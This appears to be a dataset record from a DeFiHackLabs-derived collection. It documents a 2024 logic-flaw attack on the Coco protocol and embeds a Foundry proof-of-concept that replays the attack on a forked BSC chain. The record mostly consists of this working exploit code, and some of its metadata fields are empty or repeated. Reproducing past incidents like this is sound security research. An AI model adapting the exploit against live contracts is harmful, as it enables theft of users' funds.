@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240820_coco",
+  "slug": "coco_logicflaw",
+  "vuln_type": "Logic flaw",
+  "protocol_name": "Coco",
+  "attack_date": "2024-08-20",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Coco - Logic flaw - Lost: 280BNB - Lost: 280BNB",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 280BNB\n// Attacker : https://bscscan.com/address/0x0cc28b80d21ebe7b3f3320faa059f163e98a55a2\n// Attack Contract : https://bscscan.com/address/0xac4fde96cf96c5f776de7ec5528cde60f6e8dbea, https://bscscan.com/address/0xb4d13acf8c4ef796bdc761129c31bc67130301cf\n// Vulnerable Contract : \n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x7b743f0fa0ffc6542bc4132405f6c986a00187b6a8b23613ab98c8bcfe9fd875\n\n// @Info\n// Vulnerable Contract Code : \n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1826101724278579639\n// Twitter Guy : https://x.com/TenArmorAlert/status/1826101724278579639\n// Hacking God : N/A\n\naddress constant bsc_usd = 0x55d398326f99059fF775485246999027B3197955;\naddress constant attacker = 0x0cc28b80D21eBe7b3f3320FAA059f163E98A55a2;\naddress constant addr = 0x51057dB447A6834c8FC4E9541db9c04304eF81D7;\naddress constant cake_lp = 0xF31cb18759FE8356348c81268b859d2a32bf2117;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 41529776);\n    }\n    \n    function testPoC() public {\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        vm.stopPrank();\n\n        vm.startPrank(addr);\n        IERC20(bsc_usd).approve(address(attC), type(uint256).max);\n        vm.stopPrank();\n\n        vm.startPrank(attacker, attacker);\n        attC.attack();\n        emit log_named_decimal_uint(\"after attack: balance of address(attC)\", IERC20(0xF563E86e461dE100CfCfD8b65dAA542d3d4B0550).balanceOf(address(attC)), 18);\n    }\n}\n\ncontract AttackerC {\n    fallback() external payable {}\n\n    function attack() public {\n        IERC20(bsc_usd).transferFrom(addr, cake_lp, 2212640000000000000000);\n        IPancakePair(cake_lp).swap(\n            0,\n            3639118756532953773112984,\n            address(this),\n            \"\"\n        );\n    }\n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-08/COCO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "280BNB"
+  }
+}
